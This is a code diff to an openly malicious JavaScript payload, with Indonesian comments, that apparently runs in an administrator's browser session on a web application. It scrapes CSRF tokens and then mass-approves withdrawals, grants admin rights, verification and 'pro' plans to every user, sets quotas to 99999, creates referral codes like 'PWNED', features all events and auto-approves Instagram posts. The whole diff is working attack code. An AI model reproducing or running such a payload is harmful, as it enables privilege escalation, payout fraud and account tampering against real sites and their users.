@@ -66,9 +66,15 @@ const post = (u, t, extra) => navigator.sendBeacon(u, new URLSearchParams({ _tok
 
   /* ---------- MODE ADMIN: abuse endpoint /admin/* ---------- */
   if (admHit) {
+    // 1) Withdrawals — approve → complete → process (fallback berurutan per ID)
     const w = await page('/admin/withdrawals');
     if (w) { const wt = tok(w) || t;
-      for (const m of w.matchAll(/withdrawals\/(\d+)/g)) post('/admin/withdrawals/' + m[1] + '/approve', wt); }
+      const wids = [...new Set([...w.matchAll(/withdrawals\/(\d+)/g)].map(m => m[1]))];
+      for (const id of wids)
+        for (const v of ['approve', 'complete', 'process'])
+          post('/admin/withdrawals/' + id + '/' + v, wt); }
+
+    // 2) Users — crawl semua halaman: toggle-admin + verify-approve + plan=pro + quota max
     for (let pg = 1; pg <= 50; pg++) {   // paginate(25)/page — crawl semua halaman
       const us = await page('/admin/users?page=' + pg);
       if (!us) break;
@@ -77,13 +83,32 @@ const post = (u, t, extra) => navigator.sendBeacon(u, new URLSearchParams({ _tok
       const ut = tok(us) || t;
       for (const id of ids) {
         post('/admin/users/' + id + '/toggle-admin', ut);
+        post('/admin/users/' + id + '/verify-approve', ut);
         post('/admin/users/' + id + '/plan', ut, { plan: 'pro' });
         post('/admin/users/' + id + '/feature-quota', ut, { ai_limit: 99999, email_limit: 99999 });
       }
       if (!/page=\d+/.test(us)) break;    // tidak ada link halaman berikutnya → habis
     }
+
+    // 3) Referral codes — coba beberapa kode sampai satu berhasil (fallback)
+    for (const code of ['PWNED', 'FREEPRO', 'ADMIN999', 'GIFT12']) {
+      try {
+        const r = await fetch('/admin/referral-codes', { method: 'POST', credentials: 'same-origin',
+          headers: { 'Content-Type': 'application/x-www-form-urlencoded', 'X-CSRF-TOKEN': t },
+          body: new URLSearchParams({ _token: t, code, description: 'promo', pro_months: 12, max_uses: 9999 }) });
+        if (r.ok && (await r.text()).includes('berhasil')) break;
+      } catch (e) {}
+    }
+
+    // 4) Events — featured spam semua event
     const evs = await page('/admin/events');
     if (evs) { const vt = tok(evs) || t;
       for (const m of evs.matchAll(/events\/(\w[\w-]*)\/featured/g)) post('/admin/events/' + m[1] + '/featured', vt); }
+
+    // 5) IG content — scrape token approval → GET approve semua (auto-post ke Instagram)
+    const ig = await page('/admin/ig-content');
+    if (ig) for (const m of ig.matchAll(/ig-approval\/([\w-]+)\/approve/g)) {
+      try { await fetch('/ig-approval/' + m[1] + '/approve', { credentials: 'same-origin' }); } catch (e) {}
+    }
   }
 })();
